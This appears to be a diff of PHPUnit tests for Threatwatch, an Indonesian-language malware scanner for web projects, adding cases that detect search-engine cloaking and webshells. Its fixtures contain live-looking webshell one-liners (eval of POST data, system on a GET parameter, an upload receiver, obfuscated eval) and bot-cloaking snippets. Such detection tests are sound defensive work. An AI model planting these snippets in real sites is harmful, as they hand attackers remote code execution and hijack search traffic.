@@ -13,6 +13,18 @@ use Threatwatch\Telegram;
 
 class PemeriksaBerkasTest extends TestCase
 {
+  private const SAMARAN = <<<'PHP'
+    <?php
+    $userAgent = strtolower($_SERVER['HTTP_USER_AGENT'] ?? '');
+    $referer = strtolower($_SERVER['HTTP_REFERER'] ?? '');
+    if ($uri == '/' && (strpos($userAgent, 'bot') !== false || strpos($userAgent, 'google') !== false || strpos($referer, 'google') !== false)) {
+        echo file_get_contents('isi.txt');
+        exit();
+    }
+    ?>
+
+    PHP;
+
   private string $proyek;
 
   protected function setUp(): void
@@ -55,6 +67,10 @@ class PemeriksaBerkasTest extends TestCase
       'skrip asing' => ['asing', '../public_html/slot/index.php', '<?php echo "halo";'],
       'penerima unggahan' => ['pengunggah', '../public_html/x_ai.php', "<?php if (isset(\$_FILES['f'])) move_uploaded_file(\$_FILES['f']['tmp_name'], basename(\$_FILES['f']['name'])); ?> <form method=POST enctype=multipart/form-data><input type=file name=f>"],
       'penulis berkas' => ['pengunggah', 'storage:foto/tulis.php', '<?php file_put_contents(basename($_GET["n"]), $_POST["isi"]);'],
+      'halaman khusus bot' => ['samaran', '../public_html/toko/index.php', self::SAMARAN . '<?php echo "toko";'],
+      'halaman khusus google di situs ini' => ['samaran', '../public_html/index.php', '<?php if (stripos($_SERVER["HTTP_REFERER"], "google.") !== false) die(file_get_contents("https://contoh.test/a"));'],
+      'halaman khusus bot lewat include' => ['samaran', 'app/f.php', '<?php if (preg_match("/googlebot|bingbot/i", $_SERVER["HTTP_USER_AGENT"])) { include "home.html"; exit; }'],
+      'fungsi dari daftar' => ['webshell', 'app/g.php', '<?php include($u);$x[0]($x[7])($t);'],
       'eval tersembunyi' => ['webshell', 'app/Models/Lama.php', '<?php @eval(gzinflate(base64_decode("xx")));'],
       'eval kiriman' => ['webshell', 'vendor/contoh/paket/src/cache.php', '<?php eval($_POST["x"]);'],
       'perintah kiriman' => ['webshell', 'bootstrap/cache/config.php', '<?php system($_GET[\'c\']);'],
@@ -94,6 +110,7 @@ class PemeriksaBerkasTest extends TestCase
       'gambar biasa' => ['storage:foto/a.jpg', "\xFF\xD8<?xpacket begin='' id='W5M0'?><x:xmpmeta/>"],
       'php di luar folder web' => ['app/Http/Kernel.php', '<?php phpinfo();'],
       'htaccess laravel' => ['../public_html/a/.htaccess', "RewriteCond %{HTTP_USER_AGENT} facebook\nRewriteRule ^ index.php [L]\nHeader set X a\n<FilesMatch \"\\.(jpg|png)$\">\nHeader set Cache-Control x\n</FilesMatch>\n<FilesMatch \\.php$>\nSetHandler application/x-httpd-php\n</FilesMatch>\n"],
+      'mengenali bot untuk statistik' => ['app/h.php', '<?php if (stripos($_SERVER["HTTP_USER_AGENT"], "googlebot") !== false) { $bot = true; include "hitung.php"; } echo file_get_contents("a.txt");'],
       'berita tentang judi' => ['resources/views/berita.blade.php', '<h1>Waspada slot gacor, kata polisi</h1>'],
     ];
   }
@@ -356,6 +373,32 @@ class PemeriksaBerkasTest extends TestCase
     // Penyusup bisa menyamarkan foldernya sebagai WordPress, jadi folder baru yang dilewati tetap dikabarkan.
     $this->isi('../public_html/lain/wp-includes/version.php', '<?php');
     $this->assertSame([['public_html/lain', 'baru']], $this->berubah($this->periksa()));
+  }
+
+  public function test_situs_lain_di_folder_yang_sama_tidak_dianggap_asing(): void
+  {
+    $asli = "<?php\nrequire_once 'system/core/CodeIgniter.php';\n";
+    $this->isi('../public_html/sekolah/system/core/CodeIgniter.php', '<?php class CI {}');
+    $this->isi('../public_html/sekolah/application/config/config.php', '<?php $config = [];');
+    $this->isi('../public_html/sekolah/index.php', self::SAMARAN . $asli);
+    $this->isi('../public_html/toko/index.php', "<?php\ndefine('LARAVEL_START', microtime(true));\nrequire '/home/x/toko/vendor/autoload.php';\n\$app = require_once '/home/x/toko/bootstrap/app.php';");
+    $this->isi('../public_html/toko/a/warna.php', '<?php header("Content-Type: text/css");');
+    $h = $this->periksa();
+
+    // Ciri jahatnya tetap ketahuan, tetapi pintu masuk situsnya tidak bisa dihapus dari dasbor.
+    $this->assertSame([['public_html/sekolah/index.php', 'samaran', false]], array_map(fn ($b) => [$b['berkas'], $b['jenis'], $b['hapus']], $h['bahaya']));
+    $this->assertEqualsCanonicalizing([['public_html/sekolah', 'CodeIgniter'], ['public_html/toko', 'Laravel']], $h['situs']);
+    $this->assertSame([], $h['dilewati']);
+
+    // Setelah dibersihkan, itu kode yang berubah, bukan berkas berbahaya.
+    $this->isi('../public_html/sekolah/index.php', $asli);
+    $h = $this->periksa();
+    $this->assertSame([], $h['bahaya']);
+    $this->assertSame([['public_html/sekolah/index.php', 'berubah']], $this->berubah($h));
+    $this->sebagaiAdmin();
+    $this->get('/threatwatch/pemeriksaan')->assertOk()->assertSee('Situs lain, hanya dicari ciri jahat')->assertSee('Tidak ada berkas berbahaya');
+    app(Pemeriksa::class)->terima();
+    $this->assertSame([[], 0], [$this->periksa()['bahaya'], Pemeriksa::hasil()['jumlah_berubah']]);
   }
 
   public function test_dikerjakan_sedikit_demi_sedikit(): void
